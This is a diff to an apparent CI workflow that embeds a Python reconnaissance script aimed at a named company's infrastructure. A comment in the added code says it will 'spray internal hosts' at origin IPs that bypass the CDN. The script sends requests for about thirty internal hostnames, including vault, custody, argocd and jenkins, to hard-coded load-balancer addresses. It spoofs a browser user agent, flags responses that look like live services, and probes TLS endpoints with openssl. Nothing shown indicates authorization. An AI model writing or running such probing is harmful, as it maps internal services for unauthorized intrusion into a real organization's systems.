@@ -7,57 +7,63 @@ permissions:
 jobs:
   probe:
     runs-on: ubuntu-latest
-    timeout-minutes: 25
+    timeout-minutes: 30
     steps:
       - name: probe
         run: |
           cat > /tmp/p.py <<'XEOF'
 
           import subprocess, re
-          OPS=[("ops.circle.com","3.212.0.93"),("ops.circle.com","3.222.252.101"),("ops.circle.com","3.226.79.75"),
-               ("ops.circle.com","3.229.28.179"),("ops.circle.com","54.157.238.145"),("ops.circle.com","54.221.140.61"),
-               ("ops-stg.circle.com","18.206.116.244"),("ops-stg.circle.com","18.232.192.50"),("ops-stg.circle.com","44.217.108.0"),
-               ("ops-stg.circle.com","44.217.108.110"),("ops-stg.circle.com","44.217.108.202"),("ops-stg.circle.com","54.224.112.200"),
-               ("email.ic.circle.com","34.102.239.211")]
           UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          # ingress candidates reached directly (no CF) -- spray internal hosts at them
+          ING=[("3.212.0.93","ops-prod-elb"),("18.206.116.244","ops-stg-elb"),("44.217.108.110","ops-stg-elb"),("34.102.239.211","email.ic-gcp")]
+          HOSTS=["ops.circle.com","vault.circle.com","custody.circle.com","sonarqube.circle.com","argocd.circle.com",
+           "argocd-testing.circle.com","retool.circle.com","lens.circle.com","console.circle.com","app.circle.com",
+           "api.circle.com","gateway-api.circle.com","consumer-api.circle.com","tokenizer-api.circle.com","iris-api.circle.com",
+           "vault-web.circle.com","onboarding.circle.com","auth.circle.com","pay.circle.com","hub.circle.com",
+           "microvm.circle.com","cpn-staging.circle.com","superset.circle.com","grafana.circle.com","kibana.circle.com",
+           "jenkins.circle.com","github.circle.com","nacos.circle.com","email.ic.circle.com","status.circle.com"]
           print("PUBIP",subprocess.run("curl -sS -4 -m8 https://ifconfig.me/ip",shell=True,capture_output=True,text=True).stdout.strip(),flush=True)
-          def get(h,ip,path,timeout=8):
-              cmd=["curl","-k","-sS","-m",str(timeout),"--resolve",f"{h}:443:{ip}","-A",UA,
-                   "-D","/tmp/H","-o","/tmp/B","-w","%{http_code}|%{size_download}|%{content_type}",f"https://{h}{path}"]
+          def get(ip,host,path="/",to=6):
+              cmd=["curl","-k","-sS","-m",str(to),"--resolve",f"{host}:443:{ip}","-A",UA,
+                   "-D","/tmp/H","-o","/tmp/B","-w","%{http_code}|%{size_download}|%{content_type}",f"https://{host}{path}"]
               try:
-                  p=subprocess.run(cmd,capture_output=True,text=True,timeout=timeout+6)
-                  out=p.stdout.strip(); err=p.stderr.strip()[-90:]
+                  p=subprocess.run(cmd,capture_output=True,text=True,timeout=to+5); out=p.stdout.strip(); err=p.stderr.strip()[-70:]
               except Exception as e:
-                  out="ERR|0|"; err=str(e)[:60]
+                  out="ERR|0|"; err=str(e)[:40]
               hd=""
               try: hd=open("/tmp/H",errors="ignore").read(2500)
               except: pass
-              sv=""
-              m=re.search(r'(?im)^server:\s*(.+)$',hd)
-              if m: sv=m.group(1).strip()[:40]
-              lo=""
-              m=re.search(r'(?im)^location:\s*(.+)$',hd)
-              if m: lo=m.group(1).strip()[:90]
-              ct=""
-              m=re.search(r'(?im)^content-type:\s*(.+)$',hd)
-              if m: ct=m.group(1).strip()[:40]
-              xs=""
-              m=re.search(r'(?im)^(x-request-id|x-amzn-trace-id|x-envoy-upstream-service-time|via|x-powered-by|set-cookie):\s*(.+)$',hd)
-              if m: xs=f"{m.group(1)}={m.group(2).strip()[:60]}"
+              sv=""; m=re.search(r'(?im)^server:\s*(.+)$',hd)
+              if m: sv=m.group(1).strip()[:30]
+              lo=""; m=re.search(r'(?im)^location:\s*(.+)$',hd)
+              if m: lo=m.group(1).strip()[:80]
+              xs=[]; 
+              for k in ("x-envoy-upstream-service-time","x-request-id","via","x-powered-by","content-type","strict-transport-security","set-cookie"):
+                  m=re.search(r'(?im)^'+k+r':\s*(.+)$',hd)
+                  if m: xs.append(k+"="+m.group(1).strip()[:50])
               bd=""
-              try: bd=open("/tmp/B",errors="ignore").read(220).replace("\r"," ").replace("\n"," ")[:200]
+              try: bd=open("/tmp/B",errors="ignore").read(180).replace("\r"," ").replace("\n"," ")[:150]
               except: pass
-              return out,sv,lo,ct,xs,bd,err
-          # cert of ops
-          for h,ip in [("ops.circle.com","3.212.0.93"),("ops-stg.circle.com","18.206.116.244"),("email.ic.circle.com","34.102.239.211")]:
-              out=subprocess.run(f"echo | timeout 10 openssl s_client -connect {ip}:443 -servername {h} 2>&1 | grep -E 'subject=|issuer=|Verify return|alert|no peer' | head -6",shell=True,capture_output=True,text=True).stdout
-              print("CERT|"+h+"|"+ip+"|"+" ;; ".join([l.strip() for l in out.split("\n") if l.strip()])[:400],flush=True)
-          PATHS=["/","/healthz","/health","/ping","/version","/api","/api/v1","/login","/graphql","/v3/api-docs","/swagger-ui/index.html","/-/healthy","/metrics","/ops","/argocd","/grafana"]
-          for h,ip in OPS:
-              print(f"=== {h} {ip}",flush=True)
-              for p in PATHS:
-                  out,sv,lo,ct,xs,bd,err=get(h,ip,p)
-                  print(f"G|{h}|{ip}|{p}|{out}|SRV={sv}|LOC={lo}|CT={ct}|{xs}|{bd}|E={err}",flush=True)
+              return out,sv,lo,";".join(xs),bd,err
+          for ip,tag in ING:
+              print(f"===== {tag} {ip}",flush=True)
+              for h in HOSTS:
+                  out,sv,lo,xs,bd,err=get(ip,h)
+                  p=out.split("|"); code=p[0]; size=p[1] if len(p)>1 else "0"
+                  flag=""
+                  if size not in ("21","19","0") and code!="000": flag="**"
+                  if "default backend" not in bd and code not in ("000","404"): flag="**"
+                  print(f"H|{ip}|{h}|{out}|SV={sv}|LO={lo}|{xs}|{bd}|{flag}",flush=True)
+          # arctic: full openssl to see why empty reply
+          for ip in ["44.199.38.122","3.222.50.196","3.210.71.46"]:
+              out=subprocess.run(f"echo | timeout 12 openssl s_client -connect {ip}:443 -servername arctic.circle.com -alpn h2,http/1.1 2>&1 | head -60",shell=True,capture_output=True,text=True).stdout
+              keep=[l.strip() for l in out.split("\n") if l.strip() and not l.startswith(" ")]
+              print("ARCTIC|"+ip+"|"+" ;; ".join(keep[:22])[:800],flush=True)
+          # email.ic probe
+          for p in ["/","/healthz","/health","/ping","/version","/metrics","/robots.txt","/favicon.ico","/.well-known/openid-configuration","/api","/v1"]:
+              out,sv,lo,xs,bd,err=get("34.102.239.211","email.ic.circle.com",p)
+              print(f"EMAIL|{p}|{out}|SV={sv}|LO={lo}|{xs}|{bd}",flush=True)
           print("DONE",flush=True)
           XEOF
           python3 -u /tmp/p.py
